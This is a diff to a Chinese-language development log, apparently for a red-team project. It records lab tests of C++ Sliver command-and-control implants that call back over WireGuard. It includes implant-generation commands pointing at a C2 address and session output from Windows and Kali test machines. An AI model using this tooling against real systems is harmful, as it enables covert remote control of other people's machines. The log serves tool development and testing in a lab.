@@ -4037,3 +4037,46 @@ wg bootstrap harness done
 - 回归：WSL 门禁 ctest 21/21 通过；MinGW 构建 OK；`wg_noise` 通过；`test_wg_bootstrap` 对真实 server 全流程通过。
 - 下一步（用户验收）：用 `b22a831` 重新 `generate-cpp --wg 192.168.109.1:51820 …`（Windows 与 Linux），
   VM/Kali 运行 → `sessions` 期望 `Transport=wg` → `use` → `ping`/`whoami`。
+
+### 62.8 阶段 C-2 真机验收 PASS（2026-12-25）
+
+源码：子模块 `b22a831`（含 response 偏移、TCP 方向、wg_tcp 锁粒度、`tcp->dev` 悬垂指针修复）。
+server：`sliver-server-wgfix.exe`（Windows WG bind 改 `StdNetBind`，提交 `41c504b9`）+ `wg -l 51820`。
+
+**Windows（`generate-cpp --wg 192.168.109.1:51820 --os windows --arch amd64 --format exe --toolchain mingw` →
+`FAT_CD.exe` 800256 B，明文字节 sha256 `cb34455ae7488a4e…`）**
+
+```text
+[*] Session 66cf8bb4 FAT_CD - 100.64.0.25:21026 (DESKTOP-MD1B0D6) - windows/amd64
+[server] sliver (FAT_CD) > info
+  Active C2: wg://192.168.109.1:51820
+  Remote Address: 100.64.0.25:21026
+[server] sliver (FAT_CD) > ping
+[*] Ping 47902
+[*] Pong 47902
+[server] sliver (FAT_CD) > whoami
+Logon ID: DESKTOP-MD1B0D6\Dokey
+[*] Current Token ID: DESKTOP-MD1B0D6\Dokey
+[server] sliver (FAT_CD) > sessions
+ 66cf8bb4   FAT_CD   wg   100.64.0.25:21026   DESKTOP-MD1B0D6   Dokey   C:\Users\Dokey\Desktop\FAT_CD.exe (652)   windows/amd64   en-US   [ALIVE]
+```
+
+**Linux（`generate-cpp --wg 192.168.109.1:51820 --os linux --arch amd64` → `MISLEADING_PINECONE` 897288 B）**
+
+```text
+[*] Session 8d129fb2 MISLEADING_PINECONE - 100.64.0.29:49061 (kali) - linux/amd64
+[server] sliver (MISLEADING_PINECONE) > info
+  Active C2: wg://192.168.109.1:51820
+  Remote Address: 100.64.0.29:49061
+[server] sliver (MISLEADING_PINECONE) > ping
+[*] Ping 778747
+[*] Pong 778747
+[server] sliver (MISLEADING_PINECONE) > whoami
+Logon ID: kali
+[server] sliver (MISLEADING_PINECONE) > sessions
+ 8d129fb2   MISLEADING_PINECONE   wg   100.64.0.29:49061   kali   kali   ./MISLEADING_PINECONE (1681780)   linux/amd64   en-US   [ALIVE]
+```
+
+结论：**WireGuard `wg://` 传输（阶段 A/B/C）双平台真机验收 PASS**——静态密钥隧道 → key-exchange → 会话密钥隧道 →
+`MUX/1` + yamux + 签名字帧 → 会话上线（`Transport=wg`）+ `info` / `ping` / `whoami` 全部通过。
+下一阶段：**D（`wg-portfwd add/rm/list`、`wg-socks start/stop/list`、`wg-config` 验证）**。
